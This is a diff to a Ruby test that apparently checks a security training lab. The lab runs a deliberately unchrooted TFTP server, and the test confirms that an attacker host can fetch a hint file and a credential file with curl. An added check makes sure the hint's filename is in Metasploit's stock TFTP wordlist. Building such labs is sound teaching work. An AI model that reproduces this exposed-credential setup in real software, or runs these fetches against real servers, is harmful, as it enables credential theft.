@@ -10,8 +10,9 @@ class TftpNoChrootFileReadTest < PostProvisionTest
 
   # Inputs: app_directory (where the credential file lives, and an entry the
   # service must serve), username, password and strings_to_leak (all must be in
-  # the credential file) and directory (where the hint file goes; must equal the
-  # tftpd_hpa service's own directory).
+  # the credential file), directory (where the hint file goes; must equal the
+  # tftpd_hpa service's own directory) and hint_filename (the hint's name, which
+  # must be in the stock TFTP wordlist).
   # The server settings this module sets (address, secure, extra_directories)
   # are shared with the tftpd_hpa service, so the final values are read from the
   # service's json_inputs, not from this module's.
@@ -24,10 +25,11 @@ class TftpNoChrootFileReadTest < PostProvisionTest
     password  = self.json_inputs['password']&.first
     leaks     = (self.json_inputs['strings_to_leak'] || []).reject(&:empty?)
     directory = self.json_inputs['directory']&.first
-    skip!('app_directory or directory input missing') unless app_dir && directory
+    hint_name = self.json_inputs['hint_filename']&.first
+    skip!('app_directory, directory or hint_filename input missing') unless app_dir && directory && hint_name
 
     conf_file = "#{app_dir}/etc/backup.conf"
-    hint_file = "#{directory}/README.txt"
+    hint_file = "#{directory}/#{hint_name}"
 
     svc        = get_json_inputs('tftpd_hpa')
     svc_dir    = svc['directory']&.first
@@ -118,13 +120,31 @@ class TftpNoChrootFileReadTest < PostProvisionTest
         # absolute path in a tftp:// URL needs a double slash (curl drops the first).
         afetch = ->(path) { "curl -sS --max-time 20 tftp://#{rhost}:#{port}//#{path.sub(%r{\A/}, '')}" }
 
+        # 0. TFTP cannot list files: the hint's name must be one the student's
+        #    scanner tries by default (they add the TFTP directory, since the
+        #    server wants absolute paths).
+        stock_name = 'hint_filename is in the stock tftpbrute wordlist'
+        stock = run_on_system(attacker,
+                              "f=/usr/share/metasploit-framework/data/wordlists/tftp.txt; " \
+                              "[ -f \"$f\" ] || f=$(find / -xdev -path '*/data/wordlists/tftp.txt' 2>/dev/null | head -1); " \
+                              "[ -n \"$f\" ] || { echo NO_LIST; exit 0; }; " \
+                              "grep -qxF -- #{Shellwords.escape(hint_name.to_s)} \"$f\" && echo IN_LIST \"$f\" || echo NOT_IN_LIST \"$f\"")
+        stock_out = stock[:stdout].to_s
+        if stock_out.include?('NOT_IN_LIST')
+          fail_check(stock_name, "#{hint_name} is not in #{stock_out.split.last}, so the scanner's defaults will not find it", tier: 3)
+        elsif stock_out.include?('IN_LIST')
+          pass_check(stock_name, "#{hint_name} is in #{stock_out.split.last} on #{attacker}", tier: 3)
+        else
+          fail_check(stock_name, "could not find the stock wordlist on #{attacker} (#{stock_out.strip[0, 200].inspect})", tier: 3)
+        end
+
         # 1. Fetch the hint by its absolute path and recover the absolute path it
         #    advertises (the student's first step: learn where the config lives).
         hint_out = run_on_system(attacker, afetch.call(hint_file), timeout: 60)[:stdout].to_s
         add_evidence('hint_from_attacker', "echo #{Shellwords.escape(hint_out)}")
         leaked_path = hint_out[%r{/\S+\.conf}]
         if hint_out.include?(conf_file)
-          pass_check('attacker reads the hint over TFTP', "README at #{hint_file} names #{conf_file}", tier: 3)
+          pass_check('attacker reads the hint over TFTP', "hint at #{hint_file} names #{conf_file}", tier: 3)
         else
           fail_check('attacker reads the hint over TFTP', "hint fetch returned #{hint_out[0, 200].inspect}", tier: 3)
         end
